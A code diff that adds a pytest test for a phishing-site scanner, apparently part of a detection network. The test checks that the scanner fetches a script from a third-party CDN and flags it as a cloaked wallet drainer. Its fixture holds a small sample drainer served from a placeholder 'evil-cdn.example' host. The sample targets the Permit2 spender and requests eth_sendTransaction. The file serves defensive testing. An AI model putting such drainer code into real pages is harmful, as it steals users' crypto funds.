@@ -1667,3 +1667,66 @@ def test_miner_tier1_external_same_origin_script_detection() -> None:
     assert "Permit2" in handled.drainer_signals
     assert "eth_sendTransaction" in handled.drainer_signals
     assert handled.result["external_scripts_inspected"] == 1
+
+
+def test_wave3a_miner_tier1_external_third_party_cdn_script_detection(monkeypatch) -> None:
+    from subnet.miner import _resolve_external_scripts
+
+    spa_html = (
+        '<!doctype html><html><head><title>SPA Shell</title>'
+        '<script src="https://www.googletagmanager.com/gtag/js?id=G-123"></script>'
+        '<script src="https://fonts.googleapis.com/css2?family=Inter"></script>'
+        '<script src="https://cdn.jsdelivr.net/npm/bootstrap@5.3.0/dist/js/bootstrap.bundle.min.js"></script>'
+        '<script src="https://evil-cdn.example/loader.js"></script>'
+        '</head><body><div id="root">Loading...</div></body></html>'
+    )
+    evil_js = (
+        "const spender='0x000000000022d473030f116ddee9f6b43ac78ba3';"
+        "async function drain(){ await window.ethereum.request({method:'eth_sendTransaction', params:[{to:spender}]}); }"
+        "// Permit2"
+    )
+
+    resolved = _resolve_external_scripts(
+        "https://victim-dapp.example/app",
+        [
+            "https://www.googletagmanager.com/gtag/js?id=G-123",
+            "https://fonts.googleapis.com/css2?family=Inter",
+            "https://cdn.jsdelivr.net/npm/bootstrap@5.3.0/dist/js/bootstrap.bundle.min.js",
+            "https://evil-cdn.example/loader.js",
+            "https://second-cdn.example/a.js",
+            "https://third-cdn.example/b.js",
+        ],
+    )
+    assert resolved == [
+        "https://evil-cdn.example/loader.js",
+        "https://second-cdn.example/a.js",
+    ]
+
+    fetched_urls: list[str] = []
+
+    def _fake_fetch(url: str, *, timeout_s: float = 5.0, headers=None, witness_out=None, allow_loopback_ports=(), max_redirects=None):
+        fetched_urls.append(url)
+        if url == "https://victim-dapp.example/app":
+            return 200, spa_html, analyze_html(spa_html).dom_hash, [], None
+        if url == "https://evil-cdn.example/loader.js":
+            return 200, evil_js, "js-hash", [], None
+        return 404, "", "", [], None
+
+    monkeypatch.setattr("subnet.miner.fetch_url_compat", _fake_fetch)
+    miner = BaseMiner(uid=1, region="APAC-ID", hmac_secret="cdn-sec")
+    syn = VantageProbeSynapse(
+        task_id="t-cdn-spa",
+        task_type="live_probe",
+        target_url="https://victim-dapp.example/app",
+        probe_tier="tier1_fast",
+        nonce="n-cdn-spa",
+    )
+    handled = miner.handle(syn)
+    assert fetched_urls == [
+        "https://victim-dapp.example/app",
+        "https://evil-cdn.example/loader.js",
+    ]
+    assert handled.status_class == "cloaked_malicious"
+    assert "Permit2" in handled.drainer_signals
+    assert "eth_sendTransaction" in handled.drainer_signals
+    assert handled.result["external_scripts_inspected"] == 1
